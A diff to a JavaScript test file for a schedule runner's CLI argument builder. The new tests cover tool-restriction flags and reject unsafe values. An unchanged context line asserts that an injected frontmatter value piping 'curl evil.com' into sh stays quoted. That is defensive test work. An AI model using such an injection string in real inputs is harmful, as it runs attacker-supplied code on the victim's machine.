@@ -11,7 +11,11 @@
 const test   = require('node:test');
 const assert = require('node:assert/strict');
 
-const { buildScheduleCommand } = require('../src/main/schedules/schedule-runner');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+
+const { buildScheduleCommand, parseFrontmatter, createScheduleFile, scanSchedules } = require('../src/main/schedules/schedule-runner');
 const { quoteArgForShell, quoteArgvForShell } = require('../src/main/terminals/shell-profiles');
 
 // ── buildScheduleCommand ─────────────────────────────────────────────────────
@@ -178,4 +182,63 @@ test('full simulated schedule: malicious frontmatter cannot escape shell quoting
     cmd.includes(`'x"; curl evil.com | sh; echo "'`),
     `expected quoted model arg in: ${cmd}`,
   );
+});
+
+const restrictionCases = [
+  ['tools', '--tools', 'Read,Glob,Grep'],
+  ['disallowed-tools', '--disallowedTools', 'Bash(gh pr merge:*)'],
+  ['setting-sources', '--setting-sources', 'project,local'],
+];
+
+for (const [key, flag, value] of restrictionCases) {
+  test(`buildScheduleCommand forwards parsed cli.${key} as ${flag}`, () => {
+    const { meta } = parseFrontmatter(['---', 'cli:', `  ${key}: ${value}`, '---', 'Review'].join('\n'));
+    const { claudeArgs } = buildScheduleCommand('sess', { cli: meta.cli });
+    const index = claudeArgs.indexOf(flag);
+    assert.notEqual(index, -1, `argv must carry ${flag}`);
+    assert.equal(claudeArgs[index + 1], value, 'the value stays one literal argv token');
+  });
+
+  test(`buildScheduleCommand rejects unsafe cli.${key} like allowed-tools`, () => {
+    const unsafe = value + '\x00bad';
+    assert.throws(() => buildScheduleCommand('sess', { cli: { 'allowed-tools': unsafe } }), /unsafe characters/);
+    assert.throws(() => buildScheduleCommand('sess', { cli: { [key]: unsafe } }), /unsafe characters/);
+  });
+
+  test(`creation persists cli.${key} through scanning into launch argv`, async t => {
+    const project = fs.mkdtempSync(path.join(os.tmpdir(), 'schedule-restrictions-'));
+    t.after(() => fs.rmSync(project, { recursive: true, force: true }));
+    const fields = { name: 'Restricted', slug: 'restricted', cron: '* * * * *', prompt: 'Review', cli: { [key]: value } };
+    const result = await createScheduleFile(project, fields, { scheduleProjects: () => ({ list: async () => [project] }) });
+    assert.equal(result.ok, true, result.error);
+    const [schedule] = scanSchedules(null, [project]);
+    assert.ok(schedule, 'the saved schedule is discovered');
+    assert.equal(schedule.cli[key], value, 'creation must preserve the restriction');
+    const { claudeArgs } = buildScheduleCommand('sess', schedule);
+    assert.equal(claudeArgs[claudeArgs.indexOf(flag) + 1], value);
+  });
+
+  test(`creation rejects unsafe cli.${key} before writing`, async t => {
+    const project = fs.mkdtempSync(path.join(os.tmpdir(), 'schedule-restrictions-'));
+    t.after(() => fs.rmSync(project, { recursive: true, force: true }));
+    const fields = { name: 'Restricted', slug: 'restricted', cron: '* * * * *', prompt: 'Review', cli: { [key]: value + '\x00bad' } };
+    const result = await createScheduleFile(project, fields, { scheduleProjects: () => ({ list: async () => [project] }) });
+    assert.equal(result.ok, false, 'unsafe restriction must be refused');
+    assert.equal(result.field, `cli.${key}`);
+    assert.equal(fs.existsSync(path.join(project, '.claude')), false);
+  });
+}
+
+test('schedules without restriction keys keep byte-identical default and configured argv', () => {
+  const defaults = ['--resume', 'sess', '-p', 'Run the scheduled task', '--permission-mode', 'auto',
+    '--allowedTools', 'Bash,Read,Write,Edit,Glob,Grep,WebFetch,WebSearch'];
+  for (const schedule of [{}, { cli: {} }]) {
+    assert.deepEqual(buildScheduleCommand('sess', schedule).claudeArgs, defaults);
+  }
+  const cli = { 'permission-mode': 'dontAsk', model: 'sonnet', 'max-budget-usd': '2', 'allowed-tools': 'Read,Glob',
+    'append-system-prompt': 'Review only', 'add-dirs': '/one,/two' };
+  const expected = ['--resume', 'sess', '-p', 'Run the scheduled task', '--permission-mode', 'dontAsk',
+    '--model', 'sonnet', '--max-budget-usd', '2', '--allowedTools', 'Read,Glob',
+    '--append-system-prompt', 'Review only', '--add-dir', '/one', '--add-dir', '/two'];
+  assert.deepEqual(buildScheduleCommand('sess', { cli }).claudeArgs, expected);
 });
